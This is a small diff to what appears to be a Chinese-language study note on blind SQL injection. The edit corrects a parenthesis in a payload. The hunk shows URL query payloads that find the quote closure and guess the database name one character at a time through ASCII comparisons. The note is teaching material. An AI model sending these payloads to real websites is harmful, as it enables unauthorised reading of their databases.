@@ -73,7 +73,7 @@ tags: ["notes"]
 ```
 ?id=1' and 1=1 --+  
 ?id=1' and 1=2 --+    //用这两个语句判断闭合
-?id=1' and ascii(substr((select database()),1,1)）=115 --+    //判断库名的第一个字符是不是“s”
+?id=1' and ascii(substr((select database()),1,1)) =115 --+    //判断库名的第一个字符是不是“s”
 ```
 逐字猜很明显效率过低，可以利用ascii码
 先询问长度
